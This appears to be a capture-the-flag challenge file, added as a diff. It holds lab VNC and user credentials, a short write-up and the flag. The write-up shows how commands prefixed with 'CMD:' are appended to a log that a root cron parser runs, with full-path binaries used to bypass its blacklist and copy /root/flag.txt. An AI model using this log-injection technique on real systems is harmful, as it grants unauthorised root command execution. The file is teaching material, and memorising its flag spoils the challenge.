@@ -1,0 +1,31 @@
+Name: Minute by Minute
+Description:
+
+The system has a heartbeat.
+
+VNC Password: ctf2026
+
+CTF Username: ctfuser
+
+CTF Password: ctfpassword
+
+Write-up:
+
+1. Check running cron jobs:
+   cat /etc/cron.d/log-parser
+
+2. Read the parser script:
+   cat /opt/parser.sh
+
+3. Bypass the blacklist using full path binaries:
+   echo "CMD:/bin/cp /root/flag.txt /tmp/flag.txt" >> /var/log/app/app.log
+   or
+   echo "CMD:/bin/chmod 777 /tmp/flag.txt" >> /var/log/app/app.log
+
+4. Wait 1 minute for cron to execute.
+
+5. Read the flag:
+   cat /tmp/flag.txt
+
+Flag: 
+DISA{cr0n_l0g_1nj3ct10n}
